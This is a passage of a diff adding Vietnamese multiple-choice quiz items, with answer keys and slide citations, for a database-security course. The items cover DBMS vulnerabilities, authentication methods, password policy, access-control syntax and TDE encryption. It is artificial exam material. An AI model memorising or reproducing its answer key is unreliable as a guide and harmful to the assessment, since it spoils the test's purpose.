+      "chủ sở hữu CSDL"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.73 (GT tr.119): \"Thực tế: Người dùng CSDL chỉ để truy nhập dữ liệu nhưng lại được cấp quyền quản trị, hoặc là chủ sở hữu CSDL.\""
+  },
+  {
+    "id": 478,
+    "chapter": "Chương 5",
+    "question": "Unnecessary Enabled DBMS Features: Tin tặc có nhiều lựa chọn vị trí tấn công CSDL do những tính năng không cần thiết của CSDL làm tăng số ...",
+    "options": [
+      "câu truy vấn",
+      "tài khoản người dùng",
+      "lỗ hổng phần mềm",
+      "điểm đầu vào"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.78 (GT tr.120): \"Tin tặc có nhiều lựa chọn vị trí tấn công CSDL do những tính năng không cần thiết của CSDL làm tăng số điểm đầu vào.\""
+  },
+  {
+    "id": 479,
+    "chapter": "Chương 5",
+    "question": "Trong ví dụ về Unnecessary Enabled DBMS Features, tính năng xp_cmdshell được nêu đối với các hệ quản trị CSDL:",
+    "options": [
+      "IBM DB2 và MySQL",
+      "Oracle và IBM DB2",
+      "SQL Server và Sybase",
+      "Oracle và MySQL"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.79 (hình) (GT tr.120): \"Unnecessary Enabled DBMS Features: Ví dụ – SQL Server: xp_cmdshell; Sybase: xp_cmdshell; Oracle: Java, UTL_FILE; IBM DB2: CREATE_NOT_FENCED; MySQL: Permissions on User Table (mysql.user). GT: \"siêu thủ tục xp_cmdshell trong SQL Server và Sysbase\"\""
+  },
+  {
+    "id": 480,
+    "chapter": "Chương 5",
+    "question": "Tham số cấu hình nào của IBM DB2 nếu để ngầm định (YES) thì tất cả các máy khách kết nối đến đều được xem là tin cậy?",
+    "options": [
+      "TRUST_CLNTAUTH",
+      "ALLOW_ALLCLNTS",
+      "TRUST_ALLCLNTS",
+      "TRUST_ALLUSERS"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.80 (hình) (GT tr.121): \"Broken Configuration Management – IBM DB2: TRUST_ALLCLNTS configuration parameter – If set to default (which is YES) – all clients attempting to connect will be considered trusted\""
+  },
+  {
+    "id": 481,
+    "chapter": "Chương 5",
+    "question": "Lỗi tràn bộ đệm Heap trong hàm ... trên IBM DB2.",
+    "options": [
+      "REPLACE",
+      "REPEAT",
+      "SUBSTR",
+      "CONCAT"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.81 (GT tr.121): \"Buffer Overflow (Lỗi tràn bộ đệm): ... VD: Sâu Slammer khai thác lỗi tràn bộ đệm trên MS SQL 2000; Lỗi tràn bộ đệm Heap trong hàm REPEAT trên IBM DB2\""
+  },
+  {
+    "id": 482,
+    "chapter": "Chương 5",
+    "question": "Lỗi có thể giúp người dùng với quyền truy nhập thấp giành được quyền truy nhập cao hơn là:",
+    "options": [
+      "Privilege Abuse",
+      "Broken Configuration Management",
+      "Privilege Escalation",
+      "Excessive User & Group Privileges"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.82 (GT tr.121): \"Privilege Escalation (Leo thang đặc quyền): Lỗi có thể giúp người dùng với quyền truy nhập thấp giành được quyền truy nhập cao hơn;\""
+  },
+  {
+    "id": 483,
+    "chapter": "Chương 5",
+    "question": "Lỗi trong ... của Oracle11g R2 cho phép leo thang đặc quyền.",
+    "options": [
+      "MDSYS.RESET_INPROG_INDEX",
+      "SYS.RESET_INPROG_INDEX",
+      "MDSYS.RESET_INDEX_INPROG",
+      "MDSYS.REBUILD_INPROG_INDEX"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.83 (GT tr.122): \"Privilege Escalation (Leo thang đặc quyền): Lỗi trong MDSYS.RESET_INPROG_INDEX của Oracle11g R2 cho phép leo thang đặc quyền.\""
+  },
+  {
+    "id": 484,
+    "chapter": "Chương 5",
+    "question": "Sâu Slammer khai thác lỗi tràn bộ đệm để tấn công DoS, lây lan đến 75.000 máy chủ MS SQL 2000 trong ... phút.",
+    "options": [
+      "5",
+      "10",
+      "15",
+      "30"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.87 (GT tr.122): \"Sâu Slammer khai thác lỗi tràn bộ đệm để tấn công DoS, lây lan đến 75.000 máy chủ MS SQL 2000 trong 10 phút;\""
+  },
+  {
+    "id": 485,
+    "chapter": "Chương 5",
+    "question": "Unpatched Database (CSDL không được vá): Các mã khai thác các lỗi đã biết xuất hiện rất ... trên mạng Internet.",
+    "options": [
+      "hiếm",
+      "ít",
+      "chậm",
+      "nhanh"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.89 (GT tr.122-123): \"Unpatched Database (CSDL không được vá): Các mã khai thác các lỗi đã biết xuất hiện rất nhanh trên mạng Internet; Cần có cơ chế cập nhật/vá lỗi phù hợp.\""
+  },
+  {
+    "id": 486,
+    "chapter": "Chương 5",
+    "question": "Theo bài giảng, biện pháp nào được dùng để mã hóa dữ liệu lưu (không phải dữ liệu trên đường truyền)?",
+    "options": [
+      "Oracle ASO",
+      "Kerberos",
+      "Sử dụng SSL/TLS",
+      "Mã hóa dữ liệu kiểu trong suốt (TDE)"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.90 (GT tr.123): \"Với dữ liệu lưu: Mã hóa hệ thống file; Mã hóa dữ liệu kiểu trong suốt (TDE). Với dữ liệu trên đường truyền: Sử dụng SSL/TLS; Kerberos; Oracle ASO.\""
+  },
+  {
+    "id": 487,
+    "chapter": "Chương 5",
+    "question": "Not Doing Anything (Không làm gì cả): Chỉ dựa vào các lớp bảo vệ ..., như tường lửa,... là không đủ.",
+    "options": [
+      "ứng dụng",
+      "vật lý",
+      "bên trong",
+      "bên ngoài"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.91 (không có trong GT): \"Not Doing Anything (Không làm gì cả): Chỉ dựa vào các lớp bảo vệ bên ngoài, như tường lửa,... là không đủ; Không có lớp bảo vệ nào có thể đảm bảo an toàn tuyệt đối cho CSDL;\""
+  },
+  {
+    "id": 488,
+    "chapter": "Chương 6",
+    "question": "... là quá trình xác minh tính chân thực của các thông tin nhận dạng mà người dùng cung cấp.",
+    "options": [
+      "Mã hóa (Encryption)",
+      "Kiểm toán (Audit)",
+      "Trao quyền (Authorization)",
+      "Xác thực (Authentication)"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.4: \"Xác thực (Authentication): Là quá trình xác minh tính chân thực của các thông tin nhận dạng mà người dùng cung cấp.\""
+  },
+  {
+    "id": 489,
+    "chapter": "Chương 6",
+    "question": "Theo slide, CMND và bằng lái xe thuộc nhóm thông tin nhận dạng người dùng nào?",
+    "options": [
+      "Những cái bạn biết (What you know)",
+      "Bạn là ai (Who you are)",
+      "Bạn ở đâu (Where you are)",
+      "Bạn có gì (What you have)"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.5: \"Thông tin nhận dạng người dùng có thể gồm: Bạn là ai (Who you are)? • CMND • Bằng lái xe • Vân tay,...\""
+  },
+  {
+    "id": 490,
+    "chapter": "Chương 6",
+    "question": "Phương thức xác thực sử dụng \"Thẻ ATM + Vân tay + PIN\" là xác thực mấy nhân tố?",
+    "options": [
+      "1",
+      "2",
+      "3",
+      "4"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.6: \"Xác thực 3 nhân tố: các nhân tố xác thực trong 3 nhóm kể trên. VD: Thẻ ATM + Vân tay + PIN.\""
+  },
+  {
+    "id": 491,
+    "chapter": "Chương 6",
+    "question": "... là thành phần cơ sở của mô hình bảo mật.",
+    "options": [
+      "Xác thực",
+      "Trao quyền",
+      "Mã hóa",
+      "Kiểm toán"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.7 (GT tr.124): \"Xác thực là thành phần cơ sở của mô hình bảo mật\""
+  },
+  {
+    "id": 492,
+    "chapter": "Chương 6",
+    "question": "Trong mô hình bảo mật (dạng kim tự tháp) trên slide, thành phần Authorization trả lời câu hỏi nào?",
+    "options": [
+      "Who is it?",
+      "Who did it?",
+      "Who can see it?",
+      "Who can do it?"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.7 (hình kim tự tháp): \"Audit – Who did it?; Encryption – Who can see it?; Authorization – Who can do it?; Authentication – Who is it?\""
+  },
+  {
+    "id": 493,
+    "chapter": "Chương 6",
+    "question": "Xác thực hỗn hợp là xác thực dựa trên ...",
+    "options": [
+      "hệ điều hành hoặc hệ quản trị CSDL",
+      "hệ điều hành hoặc ứng dụng",
+      "máy khách hoặc máy chủ",
+      "ứng dụng hoặc hệ quản trị CSDL"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.8 (GT tr.124): \"Xác thực hỗn hợp (hệ điều hành hoặc hệ quản trị CSDL)\""
+  },
+  {
+    "id": 494,
+    "chapter": "Chương 6",
+    "question": "Khuyến nghị: Nên sử dụng phương pháp xác thực dựa trên ... do ... có cơ chế quản lý thông tin người dùng tương đối tốt và cơ chế xác thực mạnh.",
+    "options": [
+      "hệ quản trị CSDL",
+      "hệ điều hành",
+      "ứng dụng",
+      "máy khách"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.9 (GT tr.124): \"Nên sử dụng phương pháp xác thực dựa trên hệ điều hành do hệ điều hành có cơ chế quản lý thông tin người dùng tương đối tốt và cơ chế xác thực mạnh.\""
+  },
+  {
+    "id": 495,
+    "chapter": "Chương 6",
+    "question": "Theo slide, DB2 UDB 8.2 hỗ trợ bao nhiêu phương pháp xác thực?",
+    "options": [
+      "5",
+      "6",
+      "7",
+      "8"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.11–12 (GT tr.125): liệt kê SERVER_ENCYPT, KERBEROS, KRB_SERVER_ENCRYPT, DATA_ENCRYPT, DATA_ENCRYPT_CMP, GSSPLUGIN, GSS_SERVER_ENCRYPT (7 phương pháp)."
+  },
+  {
+    "id": 496,
+    "chapter": "Chương 6",
+    "question": "Phương pháp xác thực của DB2 UDB 8.2 trong đó xác thực thực hiện trên máy chủ và máy khách phải cung cấp tên người dùng và mật khẩu là:",
+    "options": [
+      "SERVER_ENCYPT",
+      "GSS_SERVER_ENCRYPT",
+      "KRB_SERVER_ENCRYPT",
+      "DATA_ENCRYPT"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.11 (GT tr.125): \"SERVER_ENCYPT: Xác thực thực hiện trên máy chủ và máy khách phải cung cấp tên người dùng và mật khẩu;\" (slide viết SERVER_ENCYPT)"
+  },
+  {
+    "id": 497,
+    "chapter": "Chương 6",
+    "question": "DATA_ENCRYPT: Tương tự SERVER_ENCYPT, nhưng ...",
+    "options": [
+      "dữ liệu chỉ được mã hóa nếu máy khách hỗ trợ",
+      "chỉ mật khẩu trao đổi trong phiên làm việc được mã hóa",
+      "sử dụng giao thức KERBEROS để xác thực máy khách",
+      "dữ liệu trao đổi trong cả phiên làm việc được mã hóa"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.11 (GT tr.125): \"DATA_ENCRYPT: Tương tự SERVER_ENCYPT, nhưng dữ liệu trao đổi trong cả phiên làm việc được mã hóa;\""
+  },
+  {
+    "id": 498,
+    "chapter": "Chương 6",
+    "question": "Phương pháp xác thực của DB2 UDB 8.2 trong đó truyền thông trong phiên làm việc được mã hóa nếu máy khách hỗ trợ và không được mã hóa nếu máy khách không hỗ trợ là:",
+    "options": [
+      "KRB_SERVER_ENCRYPT",
+      "DATA_ENCRYPT",
+      "DATA_ENCRYPT_CMP",
+      "GSS_SERVER_ENCRYPT"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.12 (GT tr.125): \"DATA_ENCRYPT_CMP: Xác thực tương tự SERVER_ENCYPT và truyền thông trong phiên làm việc được mã hóa nếu máy khách hỗ trợ và không được mã hóa nếu máy khách không hỗ trợ;\""
+  },
+  {
+    "id": 499,
+    "chapter": "Chương 6",
+    "question": "GSSPLUGIN là phương pháp xác thực mở rộng, cho phép sử dụng bất kỳ một phương pháp xác thực nào tuân theo GSS API. GSS API là viết tắt của:",
+    "options": [
+      "Generic Secure Service Application Program Interface",
+      "Generic Security Service Application Program Interface",
+      "Generic Security Server Application Protocol Interface",
+      "General Security System Application Program Interface"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.12 (GT tr.125): \"GSSPLUGIN: Phương pháp xác thực mở rộng, cho phép sử dụng bất kỳ một phương pháp xác thực nào tuân theo GSS API (Generic Security Service Application Program Interface);\""
+  },
+  {
+    "id": 500,
+    "chapter": "Chương 6",
+    "question": "Phương pháp xác thực mà Microsoft khuyến nghị sử dụng với MS SQL Server là:",
+    "options": [
+      "Xác thực bởi MS SQL Server",
+      "Xác thực hỗn hợp (Mixed authetication)",
+      "Xác thực bởi KERBEROS",
+      "Xác thực bởi hệ điều hành (Windows authetication)"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.13 (GT tr.125): \"Xác thực bởi hệ điều hành (Windows authetication) • MS SQL hoàn toàn dựa vào hệ điều hành để xác thực người dùng … • Là phương pháp xác thực Microsoft khuyến nghị sử dụng.\""
+  },
+  {
+    "id": 501,
+    "chapter": "Chương 6",
+    "question": "Trong xác thực hỗn hợp (Mixed authetication) của MS SQL Server, xác thực bởi Windows được thực hiện nếu máy khách hỗ trợ:",
+    "options": [
+      "NTLM hoặc Kerberos",
+      "NTLM hoặc GSS API",
+      "LDAP hoặc Kerberos",
+      "SSL hoặc NTLM"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.13 (GT tr.125): \"Xác thực bởi Windows – Được thực hiện nếu máy khách hỗ trợ NTLM (NT LAN Manager) hoặc Kerberos.\""
+  },
+  {
+    "id": 502,
+    "chapter": "Chương 6",
+    "question": "Oracle hỗ trợ nhiều phương pháp xác thực, trong đó, 2 phương pháp được sử dụng phổ biến là:",
+    "options": [
+      "Xác thực bởi hệ điều hành và Xác thực hỗn hợp",
+      "Xác thực bởi hệ điều hành và Xác thực bởi Oracle Server",
+      "Xác thực bởi LDAP và Xác thực bởi hệ điều hành",
+      "Xác thực bởi KERBEROS và Xác thực bởi Oracle Server"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.14 (GT tr.125): \"Oracle hỗ trợ nhiều phương pháp xác thực, trong đó, 2 phương pháp được sử dụng phổ biến là: Xác thực bởi hệ điều hành … Xác thực bởi Oracle Server\""
+  },
+  {
+    "id": 503,
+    "chapter": "Chương 6",
+    "question": "Đâu KHÔNG phải là biện pháp quản lý và sử dụng những người dùng có quyền quản trị CSDL theo slide?",
+    "options": [
+      "Nhận dạng danh sách người dùng có quyền quản trị CSDL",
+      "Giám sát hoạt động của người dùng quản trị trên CSDL",
+      "Dùng người dùng có quyền quản trị cho các thao tác dữ liệu của ứng dụng",
+      "Hạn chế đến tối thiểu số lượng người dùng có quyền quản trị trên CSDL"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.16 (GT tr.125–126): \"Hạn chế đến tối thiếu số lượng người dùng có quyền quản trị trên CSDL. Không sử dụng người dùng có quyền quản trị trong các thao thác dữ liệu của các ứng dụng.\""
+  },
+  {
+    "id": 504,
+    "chapter": "Chương 6",
+    "question": "Mặc dù có nhiều công nghệ xác thực, nhưng xác thực dựa trên ... vẫn là phương pháp được sử dụng phổ biến nhất trong xác thực người dùng CSDL.",
+    "options": [
+      "mật khẩu",
+      "vân tay",
+      "thẻ thông minh",
+      "chứng chỉ số"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.17 (GT tr.126): \"Mặc dù có nhiều công nghệ xác thực, nhưng xác thực dựa trên mật khẩu vẫn là phương pháp được sử dụng phổ biến nhất trong xác thực người dùng CSDL;\""
+  },
+  {
+    "id": 505,
+    "chapter": "Chương 6",
+    "question": "Đâu KHÔNG phải là lý do cho sự phổ biến của việc sử dụng mật khẩu trong xác thực người dùng CSDL?",
+    "options": [
+      "Đảm bảo được mức an toàn tối thiểu",
+      "Đảm bảo được mức an toàn rất cao",
+      "Đơn giản, dễ sử dụng",
+      "Chi phí cài đặt, quản lý và vận hành thấp"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.17 (GT tr.126): \"Lý do cho sự phổ biến của việc sử dụng mật khẩu: Đảm bảo được mức an toàn tối thiểu; Đơn giản, dễ sử dụng; Chi phí cài đặt, quản lý và vận hành thấp.\""
+  },
+  {
+    "id": 506,
+    "chapter": "Chương 6",
+    "question": "Tính bảo mật của kỹ thuật điều khiển truy nhập sử dụng mật khẩu dựa trên:",
+    "options": [
+      "Độ dài của tên truy nhập và Tuổi thọ của mật khẩu",
+      "Độ khó đoán của mật khẩu và Số lần đăng nhập sai",
+      "Độ dài của mật khẩu và Giải thuật băm mật khẩu",
+      "Độ khó đoán của mật khẩu và Tuổi thọ của mật khẩu"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.18 (GT tr.126): \"Tính bảo mật của kỹ thuật điều khiển truy nhập sử dụng mật khẩu dựa trên: Độ khó đoán của mật khẩu … Tuổi thọ của mật khẩu\""
+  },
+  {
+    "id": 507,
+    "chapter": "Chương 6",
+    "question": "Mật khẩu cho truy nhập CSDL từ ứng dụng nên đảm bảo có đủ ... loại ký tự và độ dài từ ... ký tự trở lên.",
+    "options": [
+      "4 / 8",
+      "3 / 8",
+      "4 / 10",
+      "3 / 10"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.18 (GT tr.126): \"Mật khẩu cho truy nhập CSDL từ ứng dụng nên đảm bảo có đủ 4 loại ký tự và độ dài từ 10 ký tự trở lên.\""
+  },
+  {
+    "id": 508,
+    "chapter": "Chương 6",
+    "question": "Loại mật khẩu ít dùng trong xác thực người dùng CSDL là:",
+    "options": [
+      "Mật khẩu dùng 1 lần",
+      "Mật khẩu có thời hạn sống",
+      "Mật khẩu không hết hạn",
+      "Mật khẩu ngầm định"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.19: \"Mật khẩu không hết hạn (không nên dùng) … Mật khẩu dùng 1 lần (ít dùng trong xác thực người dùng CSDL).\""
+  },
+  {
+    "id": 509,
+    "chapter": "Chương 6",
+    "question": "Nhiều hệ quản trị CSDL, như SQL Server 7, 2000 cho phép user ... (có quyền quản trị hệ thống) không có mật khẩu (mật khẩu rỗng).",
+    "options": [
+      "admin",
+      "root",
+      "sa",
+      "dbo"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.20 (GT tr.126): \"Nhiều hệ quản trị CSDL, như SQL Server 7, 2000 cho phép user sa (có quyền quản trị hệ thống) không có mật khẩu (mật khẩu rỗng);\""
+  },
+  {
+    "id": 510,
+    "chapter": "Chương 6",
+    "question": "Trong chính sách quản lý mật khẩu \"mạnh\" của MS SQL Server, tùy chọn \"Enforce password expiration\" có ý nghĩa:",
+    "options": [
+      "Khóa tài khoản khi người dùng nhập sai mật khẩu",
+      "Bắt buộc áp dụng chính sách quản lý mật khẩu",
+      "Bắt buộc người dùng phải đổi mật khẩu ở lần đăng nhập tiếp theo",
+      "Áp dụng thời gian hết hạn cho mật khẩu"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.22: \"Enforce password policy: Bắt buộc áp dụng chính sách quản lý mật khẩu; Enforce password expiration: Áp dụng thời gian hết hạn cho mật khẩu. User must change password at next logon: Bắt buộc người dùng phải đổi mật khẩu ở lần đăng nhập tiếp theo.\""
+  },
+  {
+    "id": 511,
+    "chapter": "Chương 6",
+    "question": "Công cụ crack được nêu trong slide để kiểm tra mật khẩu CSDL là:",
+    "options": [
+      "SQLCrack",
+      "SQLDict",
+      "KeePass",
+      "SQLPass"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.25: \"Dùng công cụ crack để kiểm tra mật khẩu CSDL: SQLDict: http://ntsecurity.nu/toolbox/sqldict/\""
+  },
+  {
+    "id": 512,
+    "chapter": "Chương 6",
+    "question": "Công cụ quản lý mật khẩu được giới thiệu trong slide là:",
+    "options": [
+      "KeePass",
+      "PassKeeper",
+      "SQLDict",
+      "KeyPass"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.26: \"Sử dụng công cụ quản lý mật khẩu: KeePass\""
+  },
+  {
+    "id": 513,
+    "chapter": "Chương 6",
+    "question": "Mỗi tài khoản người dùng được cấp quyền truy nhập thông qua việc gán vào một hoặc một số ...",
+    "options": [
+      "nhóm người dùng (groups)",
+      "nhóm vai trò (roles)",
+      "lược đồ (schemas)",
+      "khung nhìn (views)"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.27 (GT tr.126): \"Mỗi tài khoản người dùng được cấp quyền truy nhập thông qua việc gán vào một hoặc một số nhóm vai trò (roles);\""
+  },
+  {
+    "id": 514,
+    "chapter": "Chương 6",
+    "question": "Các đối tượng điển hình trong CSDL gồm:",
+    "options": [
+      "Bảng, khung nhìn, chỉ số, logs giao dịch",
+      "Bảng, khung nhìn, roles, chuỗi kết nối",
+      "Bảng, file dữ liệu, thủ tục/hàm, triggers",
+      "Bảng, khung nhìn, thủ tục/hàm, triggers"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.28: \"Các đối tượng điển hình trong CSDL: Các bảng dữ liệu (tables); Các khung nhìn (views); Các thủ tục, hàm (stored procedures, functions); Các triggers\""
+  },
+  {
+    "id": 515,
+    "chapter": "Chương 6",
+    "question": "Lệnh ... <quyền truy nhập> ON <đối tượng> TO <người dùng>: từ chối truy nhập đến đối tượng cho người dùng.",
+    "options": [
+      "REJECT",
+      "REVOKE",
+      "DENY",
+      "GRANT"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.32 (GT tr.127): \"DENY <quyền truy nhập> ON <đối tượng> TO <người dùng>: từ chối truy nhập đến đối tượng cho người dùng.\""
+  },
+  {
+    "id": 516,
+    "chapter": "Chương 6",
+    "question": "Cú pháp lệnh hủy quyền truy nhập đến đối tượng trong CSDL (MS-SQL) theo slide là:",
+    "options": [
+      "REVOKE <quyền truy nhập> FROM <đối tượng> ON <người dùng>",
+      "DENY <quyền truy nhập> ON <đối tượng> FROM <người dùng>",
+      "REVOKE <quyền truy nhập> ON <đối tượng> TO <người dùng>",
+      "REVOKE <quyền truy nhập> ON <đối tượng> FROM <người dùng>"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.32 (GT tr.128): \"REVOKE <quyền truy nhập> ON <đối tượng> FROM <người dùng>: hủy quyền truy nhập (do GRANT hoặc DENY tạo) đến đối tượng từ người dùng.\""
+  },
+  {
+    "id": 517,
+    "chapter": "Chương 6",
+    "question": "Quyền truy nhập Execute được áp dụng với:",
+    "options": [
+      "bảng và view",
+      "thủ tục, hàm và trigger",
+      "bảng, view và thủ tục",
+      "view, hàm và trigger"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.33 (GT tr.126): \"Quyền truy nhập gồm: Execute: với thủ tục, hàm và trigger; SELECT, INSERT, UPDATE, DELETE và một số quyền khác với bảng, view.\""
+  },
+  {
+    "id": 518,
+    "chapter": "Chương 6",
+    "question": "Hai phương pháp phổ biến được sử dụng để bảo vệ dữ liệu lưu trong CSDL là:",
+    "options": [
+      "Mã hóa và Băm",
+      "Mã hóa và Chữ ký số",
+      "Mã hóa và Nén",
+      "Băm và Che dữ liệu"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.35 (GT tr.128): \"Hai phương pháp phổ biến được sử dụng: Mã hóa (Encryption); Băm.\""
+  },
+  {
+    "id": 519,
+    "chapter": "Chương 6",
+    "question": "Trong mã hóa CSDL, thông thường các giải thuật mã hóa ... được sử dụng.",
+    "options": [
+      "khóa công khai",
+      "khóa bất đối xứng",
+      "khóa đối xứng",
+      "băm có khóa"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.36 (GT tr.128): \"Sử dụng các giải thuật mã hóa với khóa (key) để bảo vệ dữ liệu. Thông thường các giải thuật mã hóa khóa đối xứng được sử dụng.\""
+  },
+  {
+    "id": 520,
+    "chapter": "Chương 6",
+    "question": "Đâu KHÔNG phải là giải thuật mã hóa thông dụng được nêu trong slide?",
+    "options": [
+      "RC4",
+      "3DES",
+      "AES",
+      "MD5"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.36: \"Các giải thuật mã hóa thông dụng: DES, 3DES, AES, RC2, RC4,... Các giải thuật hăm thông dụng: MD4, MD5, MD6, SHA1, SHA2, SHA3,...\""
+  },
+  {
+    "id": 521,
+    "chapter": "Chương 6",
+    "question": "Trong CSDL, phương pháp băm thường được dùng để ...",
+    "options": [
+      "mã hóa toàn bộ CSDL",
+      "mã hóa dữ liệu trên đường truyền",
+      "mã hóa mật khẩu",
+      "mã hóa chuỗi kết nối"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.36 (GT tr.128): \"Với hàm băm 1 chiều thì không giải mã được. … Thường được dùng để mã hóa mật khẩu.\""
+  },
+  {
+    "id": 522,
+    "chapter": "Chương 6",
+    "question": "Dữ liệu trong bảng có thể được mã hóa theo 2 hướng:",
+    "options": [
+      "Dùng các hàm mã hóa/giải mã trong CSDL và Mã hóa/giải mã tại lớp mạng",
+      "Dùng các hàm mã hóa/giải mã trong CSDL và Mã hóa/giải mã tại lớp ứng dụng",
+      "Mã hóa/giải mã tại hệ điều hành và Mã hóa/giải mã tại lớp ứng dụng",
+      "Mã hóa toàn bộ bằng TDE và Mã hóa bằng thiết bị lưu trữ đặc biệt"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.37 (GT tr.128–129): \"Dữ liệu trong bảng có thể được mã hóa theo 2 hướng: Sử dụng các hàm mã hóa/giải mã trong CSDL để mã hóa/giải mã khi thực hiện các thao tác ghi/đọc. … Mã hóa / giải mã dữ liệu tại lớp ứng dụng\""
+  },
+  {
+    "id": 523,
+    "chapter": "Chương 6",
+    "question": "Với các trường dữ liệu cần lập chỉ số và tìm kiếm (thường xuyên, đặc biệt là các trường khóa), ...",
+    "options": [
+      "không nên thực hiện mã hóa",
+      "nên mã hóa bằng công nghệ TDE",
+      "nên mã hóa tại lớp ứng dụng",
+      "nên mã hóa bằng hàm băm"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.38 (GT tr.129): \"Với các trường dữ liệu cần lập chỉ số và tìm kiếm (thường xuyên, đặc biệt là các trường khóa), không nên thực hiện mã hóa.\""
+  },
+  {
+    "id": 524,
+    "chapter": "Chương 6",
+    "question": "Trong mã hóa dữ liệu toàn bộ: Dữ liệu được mã hóa khi ...; Dữ liệu được giải mã sau khi được đọc từ CSDL và nạp vào bộ nhớ.",
+    "options": [
+      "nó được sao lưu ra băng từ",
+      "nó được nạp vào bộ nhớ",
+      "nó được truyền trên mạng",
+      "nó được ghi vào CSDL"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.39 (GT tr.129): \"Dữ liệu được mã hóa khi nó được ghi vào CSDL; Dữ liệu được giải mã sau khi được đọc từ CSDL và nạp vào bộ nhớ.\""
+  },
+  {
+    "id": 525,
+    "chapter": "Chương 6",
+    "question": "TDE là viết tắt của:",
+    "options": [
+      "Transparent Data Encryption",
+      "Total Data Encryption",
+      "Trusted Data Encryption",
+      "Transparent Database Encryption"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.40 (GT tr.129): \"Công nghệ Transparent Data Encryption (TDE) cho phép mã hóa từng khối dữ liệu khi nó được ghi vào CSDL và giải mã khi khối được đọc ra từ CSDL;\""
+  },
+  {
+    "id": 526,
+    "chapter": "Chương 6",
+    "question": "Theo slide, công nghệ TDE được hỗ trợ bởi các hệ quản trị CSDL:",
+    "options": [
+      "MS-SQL, Oracle, Sybase",
+      "Oracle, IBM DB2, PostgreSQL",
+      "MS-SQL, Oracle, IBM DB2",
+      "MS-SQL, Sybase, IBM DB2"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.40: \"Công nghệ TDE được hỗ trợ bởi nhiều hệ quản trị CSDL: MS-SQL; Oracle; IBM DB2.\" (GT tr.129 kể thêm MySQL)"
+  },
+  {
+    "id": 527,
+    "chapter": "Chương 6",
+    "question": "Ưu điểm của công nghệ TDE là:",
+    "options": [
+      "Không làm tăng tải máy chủ CSDL",
+      "Hoàn toàn trong suốt với người dùng",
+      "Không gây khó khăn cho việc lập chỉ số và tìm kiếm",
+      "Bảo vệ được dữ liệu khỏi bị đánh cắp kể cả khi tin tặc truy cập được CSDL"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.42 (GT tr.129): \"Ưu điểm: Hoàn toàn trong suốt với người dùng. Nhược điểm: Tăng tải máy chủ CSDL; Nếu người dùng hoặc tin tặc có thể truy cập CSDL … → không bảo vệ được dữ liệu khỏi bị đánh cắp.\""
+  },
+  {
